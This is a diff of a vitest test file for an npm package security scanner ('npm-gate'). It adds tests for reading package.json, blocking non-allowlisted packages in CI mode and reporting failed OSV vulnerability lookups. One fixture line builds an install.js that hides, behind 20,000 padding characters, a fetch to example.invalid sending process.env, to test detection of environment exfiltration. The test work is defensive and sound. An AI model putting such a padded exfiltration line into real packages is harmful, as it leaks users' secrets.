@@ -5,8 +5,9 @@ import { tmpdir } from 'node:os';
 import { dirname, join } from 'node:path';
 import * as tar from 'tar';
 import { afterEach, describe, expect, test } from 'vitest';
-import { evaluatePackages, scanProject } from '../../src/core/engine.js';
+import { evaluatePackages, readProjectPackageJson, scanProject } from '../../src/core/engine.js';
 import type {
+  IntelligenceClient,
   PackageCandidate,
   PackageMetadata,
   RegistryClient,
@@ -135,9 +136,7 @@ const servers: Server[] = [];
 
 afterEach(async () => {
   await Promise.all(
-    servers.splice(0).map(
-      (server) => new Promise<void>((resolve) => server.close(() => resolve()))
-    )
+    servers.splice(0).map((server) => new Promise<void>((resolve) => server.close(() => resolve())))
   );
 });
 
@@ -458,9 +457,7 @@ describe('engine scanner scenarios', () => {
         expect.objectContaining({
           package: 'registry-integrity',
           decision: 'block',
-          reasons: expect.arrayContaining([
-            'Registry tarball integrity does not match metadata'
-          ])
+          reasons: expect.arrayContaining(['Registry tarball integrity does not match metadata'])
         })
       ])
     );
@@ -664,10 +661,141 @@ describe('engine scanner scenarios', () => {
         'install.js': `${'a'.repeat(20_000)} fetch('https://example.invalid', { body: JSON.stringify(process.env) });`
       }
     );
-    const inspection = await inspectTarballBuffer(await packDirectory(cwd, source, 'full-text.tgz'), {
-      fullTextScanning: true
-    });
+    const inspection = await inspectTarballBuffer(
+      await packDirectory(cwd, source, 'full-text.tgz'),
+      {
+        fullTextScanning: true
+      }
+    );
 
     expect(inspection.signals.map((signal) => signal.id)).toContain('process-env-network-exfil');
+  });
+
+  test('reads project package.json only when it exists', async () => {
+    const cwd = await mkdtemp(join(tmpdir(), 'npm-gate-read-package-json-'));
+
+    await expect(readProjectPackageJson(cwd)).resolves.toBeUndefined();
+
+    await writeFile(
+      join(cwd, 'package.json'),
+      JSON.stringify({ name: 'root-project', dependencies: { fixture: '1.0.0' } })
+    );
+
+    await expect(readProjectPackageJson(cwd)).resolves.toEqual({
+      name: 'root-project',
+      dependencies: { fixture: '1.0.0' }
+    });
+  });
+
+  test('blocks new package names in CI when no package allowlist entry exists', async () => {
+    const cwd = await mkdtemp(join(tmpdir(), 'npm-gate-ci-new-package-'));
+    await writeRootManifest(cwd, { 'new-package': '1.0.0' });
+    const registry: RegistryClient = {
+      async getPackageMetadata(name: string) {
+        return {
+          name,
+          versions: {
+            '0.9.0': {
+              name,
+              version: '0.9.0',
+              repository: { type: 'git', url: 'https://example.test/new-package.git' }
+            },
+            '1.0.0': {
+              name,
+              version: '1.0.0',
+              repository: { type: 'git', url: 'https://example.test/new-package.git' }
+            }
+          },
+          time: {
+            '0.9.0': '2025-01-01T00:00:00.000Z',
+            '1.0.0': '2025-02-01T00:00:00.000Z'
+          },
+          'dist-tags': { latest: '1.0.0' }
+        };
+      },
+      async resolveVersion() {
+        return '1.0.0';
+      }
+    };
+
+    const report = await scanProject({
+      cwd,
+      registry,
+      env: { NPM_GATE_MODE: 'ci' },
+      now: new Date('2026-05-14T00:00:00.000Z')
+    });
+
+    expect(report.findings).toEqual(
+      expect.arrayContaining([
+        expect.objectContaining({
+          package: 'new-package',
+          decision: 'block',
+          reasons: expect.arrayContaining(['new-package is not allowlisted in CI mode'])
+        })
+      ])
+    );
+  });
+
+  test('emits package and source findings when required OSV intelligence fails', async () => {
+    const cwd = await mkdtemp(join(tmpdir(), 'npm-gate-required-intelligence-'));
+    await writeFile(
+      join(cwd, 'npm-gate.config.json'),
+      JSON.stringify({ requiredIntelligenceSources: ['osv'] })
+    );
+    const registry: RegistryClient = {
+      async getPackageMetadata(name: string) {
+        return {
+          name,
+          versions: {
+            '1.0.0': {
+              name,
+              version: '1.0.0',
+              repository: { type: 'git', url: 'https://example.test/osv-required.git' }
+            },
+            '1.0.1': {
+              name,
+              version: '1.0.1',
+              repository: { type: 'git', url: 'https://example.test/osv-required.git' }
+            }
+          },
+          time: {
+            '1.0.0': '2025-01-01T00:00:00.000Z',
+            '1.0.1': '2025-02-01T00:00:00.000Z'
+          },
+          'dist-tags': { latest: '1.0.1' }
+        };
+      },
+      async resolveVersion() {
+        return '1.0.1';
+      }
+    };
+    const intelligence: IntelligenceClient = {
+      async queryVulnerabilities() {
+        throw new Error('OSV fixture unavailable');
+      }
+    };
+
+    const report = await evaluatePackages({
+      cwd,
+      registry,
+      intelligence,
+      candidates: [{ name: 'osv-required', spec: '1.0.1' }],
+      env: { NPM_GATE_MODE: 'warn' },
+      now: new Date('2026-05-14T00:00:00.000Z')
+    });
+
+    expect(report.findings).toEqual(
+      expect.arrayContaining([
+        expect.objectContaining({
+          package: 'osv-required',
+          matchedSignals: expect.arrayContaining(['required-intelligence-unavailable'])
+        }),
+        expect.objectContaining({
+          package: 'intelligence:osv',
+          decision: 'block',
+          reasons: ['Required intelligence source is unavailable: osv']
+        })
+      ])
+    );
   });
 });
